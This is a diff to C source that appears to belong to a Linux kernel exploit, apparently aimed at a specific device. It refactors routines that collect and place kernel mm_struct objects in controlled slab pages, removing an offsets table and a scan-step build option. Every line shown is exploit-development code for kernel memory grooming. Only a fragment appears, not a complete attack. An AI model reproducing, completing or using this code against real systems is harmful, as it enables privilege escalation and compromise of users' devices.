@@ -941,13 +941,8 @@ static int controlled_mm_valid(uintptr_t mm) {
   uintptr_t base = mm & ~(ORDER3_SIZE - 1);
   uintptr_t offset = mm - base;
 
-#ifdef KERNELSNITCH_SCAN_STEP
-  return controlled_mm_zone_of(mm) != CONTROLLED_MM_INVALID &&
-         offset < ORDER3_SIZE && offset % KERNELSNITCH_SCAN_STEP == 0;
-#else
   return controlled_mm_zone_of(mm) != CONTROLLED_MM_INVALID &&
          offset < ORDER3_SIZE && offset % MM_STRUCT_SZ == 0;
-#endif
 }
 
 static uintptr_t controlled_mm_match_page(
@@ -1195,7 +1190,6 @@ static int collect_controlled_mm_group(size_t cpu_count, uintptr_t *base_out,
   size_t *counts = calloc(max_groups, sizeof(*counts));
   int *fds = malloc(max_groups * batch * sizeof(*fds));
   unsigned char *seen = calloc(max_groups * batch, sizeof(*seen));
-  uint16_t *offsets = calloc(max_groups * batch, sizeof(*offsets));
   int *opaque = malloc(opaque_capacity * sizeof(*opaque));
   size_t opaque_count = 0;
   size_t group_count = 0;
@@ -1204,7 +1198,7 @@ static int collect_controlled_mm_group(size_t cpu_count, uintptr_t *base_out,
   unsigned long chosen_attempt = 0;
   int result = 0;
 
-  if (!bases || !counts || !fds || !seen || !offsets || !opaque) {
+  if (!bases || !counts || !fds || !seen || !opaque) {
     SYSCHK(-1);
   }
   for (size_t i = 0; i < max_groups * batch; ++i) {
@@ -1236,7 +1230,7 @@ static int collect_controlled_mm_group(size_t cpu_count, uintptr_t *base_out,
       continue;
     }
     base = mm & ~(ORDER3_SIZE - 1);
-    uint16_t offset = (uint16_t)(mm - base);
+    slot = (mm - base) / MM_STRUCT_SZ;
     if (controlled_mm_zone_of(base) == CONTROLLED_MM_DMA32) {
       size_t refs = S918_DMA32_SKIP_SLABS * batch;
 
@@ -1268,24 +1262,9 @@ static int collect_controlled_mm_group(size_t cpu_count, uintptr_t *base_out,
               "base=%016zx hint=%d\n",
               attempt, group, base, hint_hit);
     }
-    if (group == max_groups) {
+    if (group == max_groups || slot >= batch) {
       SYSCHK(close(fd));
       continue;
-    }
-    slot = batch;
-    for (size_t j = 0; j < counts[group]; ++j) {
-      if (offsets[group * batch + j] == offset) {
-        slot = j;
-        break;
-      }
-    }
-    if (slot == batch) {
-      slot = counts[group];
-      if (slot >= batch) {
-        SYSCHK(close(fd));
-        continue;
-      }
-      offsets[group * batch + slot] = offset;
     }
     if (seen[group * batch + slot]) {
       SYSCHK(close(fd));
@@ -1338,7 +1317,6 @@ static int collect_controlled_mm_group(size_t cpu_count, uintptr_t *base_out,
                group_count, S918_PAGE_SCAN_MAX);
   }
   free(opaque);
-  free(offsets);
   free(seen);
   free(fds);
   free(counts);
